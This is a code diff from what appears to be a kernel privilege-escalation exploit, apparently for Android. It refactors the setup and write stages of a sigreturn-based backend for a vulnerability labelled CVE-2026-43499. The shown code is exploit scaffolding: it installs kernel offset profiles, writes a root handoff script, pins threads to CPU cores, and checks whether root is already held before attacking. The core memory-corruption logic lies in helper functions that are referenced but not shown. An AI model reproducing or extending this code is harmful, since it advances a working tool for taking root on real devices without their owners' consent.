@@ -10,6 +10,8 @@
 
 #include "session/backend/cve_2026_43499_sigreturn_backend.hpp"
 
+#include "session/backend/backend_steps.hpp"
+
 #include "session/backend/retry_stage.hpp"
 
 #include "attack/ops.hpp"
@@ -29,15 +31,6 @@
 
 #include <cstdint>
 #include <optional>
-
-namespace lsprivilege::route {
-    /* Neutral handoff script for middleware that does not override it. */
-    bool RoutePolicyDefaults::write_handoff_script(
-        session::ExploitSession &) noexcept {
-        attack::write_root_script();
-        return true;
-    }
-} // namespace lsprivilege::route
 
 namespace lsprivilege::session::backend {
     namespace {
@@ -192,40 +185,16 @@ namespace lsprivilege::session::backend {
     StageResult Cve2026_43499SigreturnPolicy::run_setup(
         ExploitSession &session, const profile::kernel_offsets &decoded,
         const char *debug_dir, bool force_attack) {
-        session.heap.init();
-        support::disable_rseq_for_thread();
-        kernel::set_unbuffer();
-        signal(SIGPIPE, SIG_IGN);
-        kernel::set_limit();
-        route::reserve_standard_io();
-        if (config::runtime_config_snapshot().init() != 0) {
-            pr_error("runtime configuration failed errno=%d\n", errno);
-            throw FatalError{};
-        }
-        if (debug_dir && debug_dir[0])
-            config::runtime_config_snapshot().debug_dir = debug_dir;
-        if (!session.profile.loaded()) attack::install_profile(decoded);
-        if (!force_attack && ksu_root_owned()) {
-            const auto &runtime = config::runtime_config_snapshot();
-            pr_warning("%s already has root; skipping exploit\n", runtime.manager_name());
-            return StageResult::Done;
-        }
-        attack::apply_iomem_cache();
-        support::log_startup_context();
-        support::init_p0_profile();
-        kernel::pin_to_core(
-                static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
-        pr_info("main thread running on cpu=%d\n", sched_getcpu());
-        attack::timer_reset();
-        attack::timer_mark("exploit start");
-        return StageResult::Continue;
+        return run_common_setup(session, decoded, debug_dir, force_attack,
+                                CommonSetupOptions{.init_heap = true,
+                                                   .write_root_script = false});
     }
 
     template <class M>
     Status Cve2026_43499SigreturnPolicy::attack_write(
         ExploitSession &session, const memory::WriteRequest &request,
         const char *desc) {
-        static_assert(M::sigreturn,
+        static_assert(M::kind == route::RouteKind::SigreturnStack,
                       "the sigreturn backend drives only its own middleware");
         pr_info("=== %s === target=0x%016zx mode=%d leaf=%d\n", desc,
                 request.target, static_cast<int32_t>(request.mode),
@@ -249,11 +218,15 @@ namespace lsprivilege::session::backend {
             case StageResult::Continue:
                 break;
         }
-        if (!M::prepare(session)) return StageResult::Failed;
+        if (!route::sigreturn_stack::sigreturn_prepare(session)) {
+            return StageResult::Failed;
+        }
         auto finalize = support::make_scope_exit([&session]() noexcept {
-            M::finalize(session);
+            route::sigreturn_stack::sigreturn_finalize(session);
         });
-        if (!M::write_handoff_script(session)) return StageResult::Failed;
+        if (!route::sigreturn_stack::sigreturn_write_handoff(session)) {
+            return StageResult::Failed;
+        }
         switch (w1<M>(session)) {
             case StageResult::Failed:
                 return StageResult::Failed;
